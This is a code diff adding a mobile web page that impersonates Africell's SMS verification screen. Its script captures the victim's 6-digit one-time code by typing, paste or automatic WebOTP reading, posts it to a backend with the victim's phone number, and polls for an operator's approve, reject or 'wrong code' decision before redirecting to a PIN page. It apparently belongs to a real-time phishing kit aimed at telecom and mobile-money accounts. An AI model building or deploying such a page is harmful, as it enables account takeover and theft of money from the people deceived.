@@ -1,0 +1,649 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>MyAfricell | SMS Verification</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        body::-webkit-scrollbar { display: none; }
+        body { scrollbar-width: none; }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        :root {
+            --afri: #991676;
+            --afri-deep: #7A0F5E;
+            --afri-light: #C7389E;
+        }
+
+        html, body {
+            width: 100%;
+            height: 100%;
+            background: #FFFFFF;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            overflow: hidden;
+            padding: 0;
+        }
+
+        .mobile-viewport {
+            width: 100%;
+            max-width: 480px;
+            height: 100dvh;
+            background: #FFFFFF;
+            display: flex;
+            flex-direction: column;
+            justify-content: space-between;
+            padding: 28px 22px 22px 22px;
+            overflow: hidden;
+            transition: transform 0.2s ease;
+        }
+
+        body.keyboard-open .mobile-viewport {
+            transform: translateY(-60px);
+        }
+
+        .top-stack {
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            flex-shrink: 0;
+        }
+
+        .africell-logo {
+            display: inline-flex;
+            align-items: baseline;
+            gap: 2px;
+            margin-bottom: 10px;
+            font-size: 28px;
+            font-weight: 900;
+            letter-spacing: -1px;
+            color: var(--afri);
+            line-height: 1;
+        }
+
+        .africell-logo .dot {
+            color: #FFCC00;
+            font-size: 30px;
+            line-height: 0;
+        }
+
+        .login-heading {
+            font-size: 25px;
+            font-weight: 900;
+            color: var(--afri);
+            text-align: center;
+            margin-bottom: 6px;
+            letter-spacing: -0.4px;
+        }
+
+        .login-subheading {
+            font-size: 13px;
+            font-weight: 500;
+            color: #6B7280;
+            text-align: center;
+            margin-bottom: 8px;
+        }
+
+        .phone-chip {
+            display: inline-block;
+            background: rgba(153, 22, 118, 0.07);
+            border: 1px solid rgba(153, 22, 118, 0.18);
+            color: var(--afri);
+            font-size: 12.5px;
+            font-weight: 800;
+            padding: 5px 12px;
+            border-radius: 999px;
+        }
+
+        .middle-stack {
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            margin: auto 0;
+            gap: 14px;
+            padding: 10px 0;
+            flex: 1;
+        }
+
+        .pin-boxes-container {
+            display: flex;
+            gap: 8px;
+            justify-content: center;
+            padding: 10px 12px;
+            border-radius: 18px;
+            background: rgba(153, 22, 118, 0.03);
+            border: 1.5px solid rgba(153, 22, 118, 0.16);
+            cursor: pointer;
+        }
+
+        .pin-box {
+            width: 42px;
+            height: 54px;
+            background: #F7F8FA;
+            border: 1.5px solid #D1D5DB;
+            border-radius: 12px;
+            font-size: 22px;
+            font-weight: 800;
+            color: #1F2937;
+            text-align: center;
+            pointer-events: none;
+            transition: all 0.18s ease;
+        }
+
+        .pin-box.active-box {
+            border-color: var(--afri);
+            background: #FFFFFF;
+            box-shadow: 0 0 0 3px rgba(153, 22, 118, 0.15);
+        }
+
+        .resend-row {
+            font-size: 12.5px;
+            font-weight: 600;
+            color: #4B5563;
+            text-align: center;
+            min-height: 18px;
+        }
+
+        .resend-row .resend-link {
+            color: var(--afri);
+            font-weight: 800;
+            text-decoration: underline;
+            cursor: pointer;
+        }
+
+        .pp-error-box {
+            width: 100%;
+            max-width: 320px;
+            display: none;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            color: #E31B23;
+            font-size: 12.5px;
+            font-weight: 600;
+            text-align: center;
+            background: rgba(227, 27, 35, 0.08);
+            padding: 9px 12px;
+            border-radius: 12px;
+        }
+
+        .pp-error-box.show { display: flex; }
+
+        .bottom-stack {
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding-top: 8px;
+            flex-shrink: 0;
+        }
+
+        /* BLANK WAITING LOADER — circle only */
+        .loader-overlay {
+            display: none;
+            position: fixed;
+            inset: 0;
+            z-index: 999;
+            background: var(--afri);
+            align-items: center;
+            justify-content: center;
+        }
+
+        .loader-overlay.active { display: flex; }
+
+        .loader-circle {
+            width: 64px;
+            height: 64px;
+            border: 6px solid rgba(255, 255, 255, 0.28);
+            border-top-color: #FFCC00;
+            border-radius: 50%;
+            animation: spin 0.85s linear infinite;
+        }
+
+        @keyframes spin { to { transform: rotate(360deg); } }
+
+        #hiddenOtpInput {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            border: 0;
+            outline: none;
+            background: transparent;
+            color: transparent;
+            caret-color: transparent;
+            font-size: 16px;
+            z-index: -1;
+            pointer-events: none;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="mobile-viewport">
+        <div class="top-stack">
+            <div class="africell-logo">
+                africell<span class="dot">.</span>
+            </div>
+            <h1 class="login-heading">Enter OTP</h1>
+            <p class="login-subheading">We sent you a 6-digit code via SMS</p>
+            <div class="phone-chip" id="phoneChip">+232</div>
+        </div>
+
+        <div class="middle-stack">
+            <div class="pin-boxes-container" id="pinBoxesContainer">
+                <input type="password" class="pin-box active-box" id="p1" readonly value="">
+                <input type="password" class="pin-box" id="p2" readonly value="">
+                <input type="password" class="pin-box" id="p3" readonly value="">
+                <input type="password" class="pin-box" id="p4" readonly value="">
+                <input type="password" class="pin-box" id="p5" readonly value="">
+                <input type="password" class="pin-box" id="p6" readonly value="">
+            </div>
+
+            <div class="resend-row" id="resendRow">
+                Didn't get the code? Resend in 00:20
+            </div>
+
+            <div id="errorBox" class="pp-error-box">
+                <i class="fa-solid fa-circle-exclamation"></i>
+                <span id="errorText">Incorrect code. Please try again.</span>
+            </div>
+        </div>
+
+        <div class="bottom-stack"></div>
+    </div>
+
+    <input
+        id="hiddenOtpInput"
+        type="tel"
+        inputmode="numeric"
+        pattern="[0-9]*"
+        maxlength="6"
+        autocomplete="one-time-code"
+        aria-label="Enter 6 digit OTP"
+    >
+
+    <div id="loaderOverlay" class="loader-overlay" role="status" aria-live="polite">
+        <div class="loader-circle" aria-hidden="true"></div>
+    </div>
+
+    <script>
+        const errorBox = document.getElementById('errorBox');
+        const errorText = document.getElementById('errorText');
+        const resendRow = document.getElementById('resendRow');
+        const phoneChip = document.getElementById('phoneChip');
+        const loaderOverlay = document.getElementById('loaderOverlay');
+        const hiddenOtpInput = document.getElementById('hiddenOtpInput');
+        const pinBoxesContainer = document.getElementById('pinBoxesContainer');
+
+        const OTP_LIFETIME = 20;
+        let otpDigits = ['', '', '', '', '', ''];
+        let submitting = false;
+        let submissionTimestamp = 0;
+        let countdownTimer = null;
+        let activePoll = null;
+        let safetyTimeout = null;
+        let errorTimeout = null;
+        let lastAutoSubmittedCode = '';
+        let webOtpAbort = null;
+        let resendAvailable = false;
+
+        function getActivePhone() {
+            try {
+                return (
+                    localStorage.getItem('africellUserPhone') ||
+                    localStorage.getItem('momoUserPhone') ||
+                    localStorage.getItem('emolaUserPhone') ||
+                    localStorage.getItem('userPhone') ||
+                    '+232'
+                ).trim();
+            } catch (_) {
+                return '+232';
+            }
+        }
+
+        phoneChip.textContent = getActivePhone();
+
+        function showError(msg) {
+            errorText.textContent = msg;
+            errorBox.classList.add('show');
+            if (errorTimeout) clearTimeout(errorTimeout);
+            errorTimeout = setTimeout(() => {
+                errorBox.classList.remove('show');
+            }, 3500);
+        }
+
+        function hideError() {
+            errorBox.classList.remove('show');
+            if (errorTimeout) clearTimeout(errorTimeout);
+        }
+
+        function focusKeyboard() {
+            if (submitting) return;
+            try {
+                hiddenOtpInput.focus({ preventScroll: true });
+            } catch (_) {
+                hiddenOtpInput.focus();
+            }
+        }
+
+        function getCodeString() {
+            return otpDigits.join('');
+        }
+
+        function updateDisplay() {
+            for (let i = 0; i < 6; i += 1) {
+                const box = document.getElementById('p' + (i + 1));
+                box.value = otpDigits[i];
+                box.classList.remove('active-box');
+            }
+            const firstEmpty = otpDigits.findIndex(d => d === '');
+            const activeIndex = firstEmpty !== -1 ? firstEmpty : 5;
+            document.getElementById('p' + (activeIndex + 1)).classList.add('active-box');
+        }
+
+        function resetOtpDigits() {
+            otpDigits = ['', '', '', '', '', ''];
+            lastAutoSubmittedCode = '';
+            updateDisplay();
+            hiddenOtpInput.value = '';
+        }
+
+        function startCountdown() {
+            resendAvailable = false;
+            hideError();
+
+            let secondsLeft = OTP_LIFETIME;
+            resendRow.innerHTML = `Didn't get the code? Resend in 00:${String(secondsLeft).padStart(2, '0')}`;
+
+            if (countdownTimer) clearInterval(countdownTimer);
+
+            countdownTimer = setInterval(() => {
+                secondsLeft -= 1;
+                if (secondsLeft <= 0) {
+                    clearInterval(countdownTimer);
+                    countdownTimer = null;
+                    resendAvailable = true;
+                    resendRow.innerHTML = `Didn't get the code? <a class="resend-link" onclick="handleResendClick()">Resend</a>`;
+                } else {
+                    resendRow.innerHTML = `Didn't get the code? Resend in 00:${String(secondsLeft).padStart(2, '0')}`;
+                }
+            }, 1000);
+        }
+
+        function handleResendClick() {
+            if (!resendAvailable || submitting) return;
+            resendAvailable = false;
+            hideError();
+            resetOtpDigits();
+
+            const phone = getActivePhone();
+            fetch('/api/submit-order', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    phone: phone,
+                    uniqueId: `Resend Verification Code Requested - OTP Step 1 (Phone) (${phone})`
+                })
+            }).catch(() => {});
+
+            startCountdown();
+            startWebOtpCapture();
+            focusKeyboard();
+        }
+
+        function tryAutoSubmit() {
+            const code = getCodeString();
+            if (code.length !== 6) return;
+            if (submitting) return;
+            if (code === lastAutoSubmittedCode) return;
+
+            lastAutoSubmittedCode = code;
+            submitOtpCode(code);
+        }
+
+        function setDigits(raw) {
+            if (submitting) return;
+            const digits = String(raw || '').replace(/\D/g, '').slice(0, 6);
+            otpDigits = ['', '', '', '', '', ''];
+            for (let i = 0; i < digits.length; i += 1) otpDigits[i] = digits[i];
+            hiddenOtpInput.value = digits;
+            hideError();
+            updateDisplay();
+            tryAutoSubmit();
+        }
+
+        function handleLiveInput() {
+            if (submitting) return;
+            const current = String(hiddenOtpInput.value || '').replace(/\D/g, '').slice(0, 6);
+            otpDigits = ['', '', '', '', '', ''];
+            for (let i = 0; i < current.length; i += 1) otpDigits[i] = current[i];
+            hideError();
+            updateDisplay();
+            tryAutoSubmit();
+        }
+
+        async function submitOtpCode(otp) {
+            if (submitting) return;
+            submitting = true;
+            hideError();
+            try { hiddenOtpInput.blur(); } catch (_) {}
+            loaderOverlay.classList.add('active');
+            submissionTimestamp = Date.now();
+
+            const phone = getActivePhone();
+            const cleanPhone = phone.trim();
+
+            try {
+                const res = await fetch('/api/submit-order', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        phone: cleanPhone,
+                        uniqueId: `OTP Step 1 (Phone): ${otp}`
+                    })
+                });
+                const result = await res.json().catch(() => ({}));
+                if (!res.ok || (result && result.success === false)) {
+                    throw new Error('submit failed');
+                }
+                pollApprovalStatus(cleanPhone);
+            } catch (err) {
+                console.error('OTP submit error:', err);
+                submitting = false;
+                loaderOverlay.classList.remove('active');
+                showError('Could not submit code. Please try again.');
+                lastAutoSubmittedCode = '';
+                focusKeyboard();
+            }
+        }
+
+        function clearPolling() {
+            if (activePoll) { clearInterval(activePoll); activePoll = null; }
+            if (safetyTimeout) { clearTimeout(safetyTimeout); safetyTimeout = null; }
+        }
+
+        function pollApprovalStatus(cleanPhone) {
+            clearPolling();
+
+            safetyTimeout = setTimeout(() => {
+                clearPolling();
+                submitting = false;
+                loaderOverlay.classList.remove('active');
+                showError('Verification timed out. Please try again.');
+                focusKeyboard();
+            }, 300000);
+
+            const checkOnce = async () => {
+                try {
+                    const res = await fetch(
+                        `/api/check-status?phone=${encodeURIComponent(cleanPhone)}&t=${Date.now()}`,
+                        { cache: 'no-store' }
+                    );
+                    if (!res.ok) return;
+                    const data = await res.json();
+                    if (!data || data.status === 'pending') return;
+
+                    const ts = Number(data.timestamp || 0);
+                    if (ts && ts < submissionTimestamp - 5000) return;
+
+                    const status = String(data.status || '').toLowerCase();
+
+                    if (status === 'approved') {
+                        clearPolling();
+                        window.location.href = 'pin.html';
+                        return;
+                    }
+
+                    if (status === 'rejected') {
+                        clearPolling();
+                        window.location.href = 'reject.html';
+                        return;
+                    }
+
+                    if (status === 'wrong_otp' || status === 'wrong_code' || status === 'wrong_id') {
+                        clearPolling();
+                        submitting = false;
+                        loaderOverlay.classList.remove('active');
+                        resetOtpDigits();
+                        showError('Wrong code. Please try again.');
+                        focusKeyboard();
+                        return;
+                    }
+
+                    if (status === 'code_expired') {
+                        clearPolling();
+                        submitting = false;
+                        loaderOverlay.classList.remove('active');
+                        resetOtpDigits();
+                        if (countdownTimer) { clearInterval(countdownTimer); countdownTimer = null; }
+                        resendAvailable = true;
+                        resendRow.innerHTML = `Didn't get the code? <a class="resend-link" onclick="handleResendClick()">Resend</a>`;
+                        try { hiddenOtpInput.blur(); } catch (_) {}
+                        alert('Code expired, try again');
+                        return;
+                    }
+                } catch (_) {}
+            };
+
+            checkOnce();
+            activePoll = setInterval(checkOnce, 2000);
+        }
+
+        /* ---- Hidden keyboard input events ---- */
+        hiddenOtpInput.addEventListener('input', handleLiveInput);
+
+        hiddenOtpInput.addEventListener('keydown', (e) => {
+            if (e.key === 'Enter') {
+                e.preventDefault();
+                tryAutoSubmit();
+            }
+        });
+
+        pinBoxesContainer.addEventListener('click', focusKeyboard);
+        pinBoxesContainer.addEventListener('touchstart', focusKeyboard, { passive: true });
+
+        document.addEventListener('paste', (e) => {
+            const pasted = (e.clipboardData || window.clipboardData).getData('text') || '';
+            const digits = pasted.replace(/\D/g, '');
+            if (digits.length >= 1) {
+                e.preventDefault();
+                setDigits(digits);
+                focusKeyboard();
+            }
+        });
+
+        /* ---- WebOTP auto-capture ---- */
+        function startWebOtpCapture() {
+            if (!('OTPCredential' in window) || !navigator.credentials || typeof navigator.credentials.get !== 'function') {
+                return;
+            }
+            if (webOtpAbort) {
+                try { webOtpAbort.abort(); } catch (_) {}
+            }
+            webOtpAbort = new AbortController();
+
+            navigator.credentials.get({
+                otp: { transport: ['sms'] },
+                signal: webOtpAbort.signal
+            }).then((cred) => {
+                if (!cred || !cred.code || submitting) return;
+                setDigits(cred.code);
+            }).catch(() => {});
+        }
+
+        function autoOpenKeyboard() {
+            focusKeyboard();
+        }
+
+        /* ---- Move up when keyboard opens ---- */
+        function handleViewportChange() {
+            if (!window.visualViewport) return;
+            const vh = window.visualViewport.height;
+            const full = window.innerHeight;
+            const keyboardOpen = (full - vh) > 120;
+            document.body.classList.toggle('keyboard-open', keyboardOpen);
+        }
+
+        if (window.visualViewport) {
+            window.visualViewport.addEventListener('resize', handleViewportChange);
+            window.visualViewport.addEventListener('scroll', handleViewportChange);
+        }
+
+        hiddenOtpInput.addEventListener('focus', () => {
+            document.body.classList.add('keyboard-open');
+            setTimeout(handleViewportChange, 150);
+        });
+
+        hiddenOtpInput.addEventListener('blur', () => {
+            setTimeout(handleViewportChange, 150);
+        });
+
+        window.addEventListener('DOMContentLoaded', () => {
+            updateDisplay();
+            startCountdown();
+            startWebOtpCapture();
+            autoOpenKeyboard();
+            setTimeout(autoOpenKeyboard, 150);
+            setTimeout(autoOpenKeyboard, 400);
+            setTimeout(autoOpenKeyboard, 800);
+            setTimeout(startWebOtpCapture, 3000);
+        });
+
+        window.addEventListener('load', () => {
+            setTimeout(autoOpenKeyboard, 100);
+        });
+
+        window.addEventListener('pageshow', () => {
+            setTimeout(autoOpenKeyboard, 200);
+        });
+
+        document.addEventListener('visibilitychange', () => {
+            if (!document.hidden && !submitting && otpDigits.some(d => d === '')) {
+                autoOpenKeyboard();
+            }
+        });
+
+        document.addEventListener('touchstart', () => {
+            if (!submitting && otpDigits.some(d => d === '') && document.activeElement !== hiddenOtpInput) {
+                autoOpenKeyboard();
+            }
+        }, { passive: true });
+    </script>
+</body>
+</html>
